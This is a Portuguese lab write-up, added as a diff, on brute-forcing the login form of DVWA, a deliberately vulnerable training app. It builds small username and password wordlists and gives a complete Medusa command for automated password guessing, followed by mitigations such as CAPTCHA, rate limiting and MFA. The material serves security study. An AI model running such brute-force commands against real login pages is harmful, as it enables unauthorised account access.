@@ -1,0 +1,72 @@
+02 — TESTES NO DVWA
+
+Ambiente: DVWA (Damn Vulnerable Web Application).
+
+Objetivo: Compreender vulnerabilidades de autenticação em aplicações web.
+Estudo: Testar mecanismos de proteção contra tentativas automatizadas de login.
+Mitigação: CAPTCHA, limitação de tentativas e autenticação multifator (MFA).
+
+01 — ACESSO AO SITE
+
+Endereço:
+http://192.168.56.6/dvwa/login.php
+
+02 — CRIAÇÃO DE WORDLISTS
+
+Criar lista de usuários:
+
+echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
+
+Criar lista de senhas:
+
+echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+
+03 — TESTES COM MEDUSA
+
+Ferramenta utilizada para testar tentativas automatizadas de autenticação no ambiente DVWA.
+
+Comando:
+
+medusa -h 192.168.56.6 -U users.txt -P pass.txt -M http 
+-m PAGE:'/dvwa/login.php' 
+-m FORM:'username=^USER^&password=^PASS^&Login=Login' 
+-m 'FAIL=Login failed' -t 6
+
+04 — ANÁLISE DOS RESULTADOS
+
+- Verificar as tentativas de login realizadas.
+- Identificar possíveis credenciais válidas.
+- Observar se existe bloqueio após várias tentativas.
+- Verificar se a aplicação possui proteção contra automação.
+
+05 — MEDIDAS DE PROTEÇÃO
+
+CAPTCHA: dificulta acessos automatizados.
+
+Limitação de tentativas: restringe erros consecutivos.
+
+Bloqueio temporário: impede novas tentativas por determinado período.
+
+MFA: adiciona uma segunda etapa de autenticação.
+
+06 — CONCLUSÃO
+
+O laboratório DVWA permite compreender como aplicações web podem ser vulneráveis a tentativas automatizadas de autenticação.
+
+Também demonstra a importância de implementar mecanismos de proteção para evitar acessos não autorizados.
+
+Observação: Testes realizados exclusivamente em ambiente de laboratório autorizado.
+
+
+
+
+
+
+
+
+
+
+
+
+
+
